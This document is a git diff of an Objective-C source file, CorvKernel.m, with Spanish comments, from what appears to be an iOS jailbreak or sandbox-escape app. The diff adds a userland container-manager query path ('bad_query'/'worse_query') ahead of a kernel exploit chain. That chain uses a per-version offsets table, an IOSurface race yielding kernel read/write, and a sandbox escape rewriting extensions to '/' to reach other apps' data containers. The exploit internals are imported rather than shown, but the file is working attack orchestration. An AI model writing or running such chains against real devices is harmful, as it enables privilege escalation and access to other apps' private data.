@@ -1,19 +1,20 @@
 //
-//  CorvKernel.m — ejecuta la cadena y traduce el resultado
+//  CorvKernel.m — elige backend y traduce el resultado
 //
-//  Orden real:
-//    1. offsets_init()         — tabla por versión (17.0 – 26.0.x)
-//    2. kexploit_opa334()      — carrera IOSurface + PCB de socket → kread/kwrite
-//    3. proc_self()            — nuestro proc desde el hilo del kernel
-//    4. sandbox_escape(proc)   — reescribe las extensiones del sandbox a "/"
-//    5. verificación           — abrir .../Data/Application y contar entradas
+//  Orden real (el mismo de 3106):
+//    1. bad_query / worse_query  — Kernel/MCMQuery.m (usuarios, sin kernel)
+//    2. offsets_init()           — tabla por versión (17.0 – 26.0.x)
+//    3. kexploit_opa334()        — carrera IOSurface + PCB de socket → kread/kwrite
+//    4. proc_self()              — nuestro proc desde el hilo del kernel
+//    5. sandbox_escape(proc)     — reescribe las extensiones del sandbox a "/"
+//    6. verificación             — abrir .../Data/Application y contar entradas
 //
-//  Todo el trabajo pesado corre en un pthread propio: el port aborta con
-//  pthread_exit (CorvKernelAbort), y eso no puede caer sobre un hilo de
-//  libdispatch que Swift esté usando.
+//  El kernel corre en un pthread propio: el port aborta con pthread_exit
+//  (CorvKernelAbort) y eso no puede caer sobre un hilo de libdispatch.
 //
 #import "CorvKernel.h"
 #import "CorvKernelAbort.h"
+#import "MCMQuery.h"
 #import "kexploit/kexploit_opa334.h"
 #import "kexploit/kutils.h"
 #import "kexploit/machine_info.h"
@@ -32,10 +33,11 @@ typedef struct {
 } CorvKernelJob;
 
 static volatile int g_running = 0;   // 1 mientras corre la cadena
-static volatile int g_live = 0;      // 1 cuando kread/kwrite ya funcionan
+static volatile int g_live = 0;      // 1 cuando el acceso ya está levantado
 static volatile int g_attempted = 0; // 1 en cuanto la cadena tocó el kernel una vez
 static int g_status = CORV_KERNEL_OK;
-static char g_diag[640] = "sin ejecutar";
+static char g_backend[24] = "\xe2\x80\x94";   // "—"
+static char g_diag[768] = "sin ejecutar";
 static char g_summary[256] = "";
 
 // MARK: - Lectura del entorno
@@ -90,14 +92,28 @@ static BOOL corv_is_a10_on_17(void) {
     return corv_cpu_family() == CPUFAMILY_ARM_HURRICANE && v.majorVersion == 17;
 }
 
+static BOOL corv_kernel_offsets_ok(void) {
+    if (!corv_ios_in_table()) return NO;
+    if (corv_is_a10_on_17()) return NO;
+    return YES;
+}
+
 int corv_kernel_supported(void) {
 #if TARGET_OS_SIMULATOR
     return 0;
 #else
-    if (!corv_ios_in_table()) return 0;
-    if (corv_is_a10_on_17()) return 0;
-    return 1;
+    // MCM cubre 26.x (y en la práctica 17–18.x también responde a la SPI).
+    if (corv_mcm_available()) return 1;
+    return corv_kernel_offsets_ok() ? 1 : 0;
 #endif
+}
+
+const char *corv_kernel_backend(void) {
+    return g_backend;
+}
+
+const char *corv_kernel_app_group(void) {
+    return corv_mcm_group_name();
 }
 
 const char *corv_kernel_device_summary(void) {
@@ -126,7 +142,7 @@ int corv_kernel_container_count(void) {
     return best;
 }
 
-// MARK: - Hilo de la cadena
+// MARK: - Hilo de la cadena DarkSword
 
 static void *corv_kernel_thread(void *arg) {
     CorvKernelJob *job = (CorvKernelJob *)arg;
@@ -163,6 +179,35 @@ static void *corv_kernel_thread(void *arg) {
     return NULL;
 }
 
+/// Devuelve CORV_KERNEL_OK o el error del port. Sólo se llama una vez por proceso.
+static int corv_run_kernel_chain(void) {
+    corv_kexec_reset();
+    // Desde aquí el proceso ya no es virgen: no habrá segunda pasada.
+    __atomic_store_n(&g_attempted, 1, __ATOMIC_SEQ_CST);
+
+    CorvKernelJob job = { CORV_KERNEL_ERR_CHAIN };
+    pthread_attr_t attr;
+    pthread_attr_init(&attr);
+    pthread_attr_set_qos_class_np(&attr, QOS_CLASS_USER_INITIATED, 0);
+
+    pthread_t thread;
+    int created = pthread_create(&thread, &attr, corv_kernel_thread, &job);
+    pthread_attr_destroy(&attr);
+
+    if (created != 0) return CORV_KERNEL_ERR_THREAD;
+
+    pthread_join(thread, NULL);
+    int result = job.rc;
+    if (corv_kexec_aborting() && result != CORV_KERNEL_OK) {
+        result = CORV_KERNEL_ERR_ABORT;
+    }
+    if (result == CORV_KERNEL_OK) {
+        int visible = corv_kernel_container_count();
+        if (visible <= 0) result = CORV_KERNEL_ERR_FS;
+    }
+    return result;
+}
+
 // MARK: - API
 
 int corv_kernel_status(void) {
@@ -172,12 +217,13 @@ int corv_kernel_status(void) {
 int corv_kernel_escape(void) {
     if (__atomic_load_n(&g_live, __ATOMIC_SEQ_CST)) return CORV_KERNEL_OK;
 
-    // Una segunda pasada sobre un proceso ya tocado por la cadena puede dejar el
-    // kernel inestable: se exige reiniciar la app en vez de reintentar a ciegas.
+    // Una segunda pasada sobre un proceso ya tocado por el kexploit puede dejar
+    // el kernel inestable: se exige reiniciar la app en vez de reintentar a ciegas.
+    // (MCM no marca esta bandera: es repetible sin riesgo.)
     if (__atomic_load_n(&g_attempted, __ATOMIC_SEQ_CST)) {
         g_status = CORV_KERNEL_ERR_RETRY;
         snprintf(g_diag, sizeof(g_diag),
-                 "la cadena ya se ejecutó en este proceso; cierra y abre la app para reintentar");
+                 "la cadena de kernel ya se ejecutó en este proceso; cierra y abre la app para reintentar");
         return CORV_KERNEL_ERR_RETRY;
     }
 
@@ -190,36 +236,33 @@ int corv_kernel_escape(void) {
     int result = CORV_KERNEL_OK;
 
     @autoreleasepool {
-        if (!corv_kernel_supported()) {
-            result = corv_is_a10_on_17() ? CORV_KERNEL_ERR_CPU : CORV_KERNEL_ERR_OS;
+        // 1. Usuarios: bad_query → worse_query. No toca el kernel y se puede
+        //    repetir sin reiniciar la app.
+        int mcm = corv_mcm_escape();
+        int visible = corv_kernel_container_count();
+
+        if (mcm == CORV_MCM_OK && visible > 0) {
+            snprintf(g_backend, sizeof(g_backend), "%s", corv_mcm_backend());
+            result = CORV_KERNEL_OK;
+        } else if (mcm == CORV_MCM_OK) {
+            // La extensión se consumió pero el árbol sigue vacío: se intenta kernel.
+            result = CORV_KERNEL_ERR_MCM_FS;
         } else {
-            corv_kexec_reset();
-            // Desde aquí el proceso ya no es virgen: no habrá segunda pasada.
-            __atomic_store_n(&g_attempted, 1, __ATOMIC_SEQ_CST);
+            result = mcm;
+        }
 
-            CorvKernelJob job = { CORV_KERNEL_ERR_CHAIN };
-            pthread_attr_t attr;
-            pthread_attr_init(&attr);
-            pthread_attr_set_qos_class_np(&attr, QOS_CLASS_USER_INITIATED, 0);
-
-            pthread_t thread;
-            int created = pthread_create(&thread, &attr, corv_kernel_thread, &job);
-            pthread_attr_destroy(&attr);
-
-            if (created != 0) {
-                result = CORV_KERNEL_ERR_THREAD;
-            } else {
-                pthread_join(thread, NULL);
-                result = job.rc;
-                if (corv_kexec_aborting() && result != CORV_KERNEL_OK) {
-                    result = CORV_KERNEL_ERR_ABORT;
-                }
+        // 2. Kernel: sólo si el primero no bastó y esta versión está en la tabla.
+        if (result != CORV_KERNEL_OK && corv_kernel_offsets_ok()) {
+            int kernel = corv_run_kernel_chain();
+            if (kernel == CORV_KERNEL_OK) {
+                snprintf(g_backend, sizeof(g_backend), "darksword");
+                result = CORV_KERNEL_OK;
+            } else if (result == CORV_KERNEL_OK || result == CORV_KERNEL_ERR_MCM_FS) {
+                // Sin backend usuario, el error que importa es el del kernel.
+                result = kernel;
             }
-
-            if (result == CORV_KERNEL_OK) {
-                int visible = corv_kernel_container_count();
-                if (visible <= 0) result = CORV_KERNEL_ERR_FS;
-            }
+        } else if (result != CORV_KERNEL_OK && corv_is_a10_on_17()) {
+            result = CORV_KERNEL_ERR_CPU;
         }
     }
 
@@ -228,16 +271,16 @@ int corv_kernel_escape(void) {
         __atomic_store_n(&g_live, 1, __ATOMIC_SEQ_CST);
     }
 
-    int visible = corv_kernel_container_count();
+    int shown = corv_kernel_container_count();
     switch (result) {
         case CORV_KERNEL_OK:
             snprintf(g_diag, sizeof(g_diag),
-                     "escape OK · %d contenedores visibles · kread/kwrite activos",
-                     visible < 0 ? 0 : visible);
+                     "%s · %d contenedores visibles",
+                     g_backend, shown < 0 ? 0 : shown);
             break;
         case CORV_KERNEL_ERR_OS:
             snprintf(g_diag, sizeof(g_diag),
-                     "sin offsets para esta versión: la tabla cubre iOS 17.0 – 26.0.x");
+                     "la tabla de offsets cubre iOS 17.0 – 26.0.x; en esta versión usa bad_query");
             break;
         case CORV_KERNEL_ERR_CPU:
             snprintf(g_diag, sizeof(g_diag),
@@ -273,11 +316,27 @@ int corv_kernel_escape(void) {
             snprintf(g_diag, sizeof(g_diag),
                      "la cadena ya se ejecutó en este proceso; cierra y abre la app para reintentar");
             break;
+        case CORV_KERNEL_ERR_MCM_LIB:
+            snprintf(g_diag, sizeof(g_diag),
+                     "acceso: %s", corv_mcm_diagnostic());
+            break;
+        case CORV_KERNEL_ERR_MCM_SYMS:
+        case CORV_KERNEL_ERR_MCM_QUERY:
+        case CORV_KERNEL_ERR_MCM_DENIED:
+        case CORV_KERNEL_ERR_MCM_TOKEN:
+        case CORV_KERNEL_ERR_MCM_CONSUME:
+        case CORV_KERNEL_ERR_MCM_FS:
+        case CORV_KERNEL_ERR_MCM_GROUP:
+        case CORV_KERNEL_ERR_MCM_NOAPI:
+            snprintf(g_diag, sizeof(g_diag), "acceso: %s", corv_mcm_diagnostic());
+            break;
         default:
             snprintf(g_diag, sizeof(g_diag), "resultado desconocido (%d)", result);
             break;
     }
 
+    // Si el kernel no se usó, la cadena sigue disponible para un reinicio limpio:
+    // MCM es repetible, así que no se marca g_attempted en ese camino.
     __atomic_store_n(&g_running, 0, __ATOMIC_SEQ_CST);
     return result;
 }
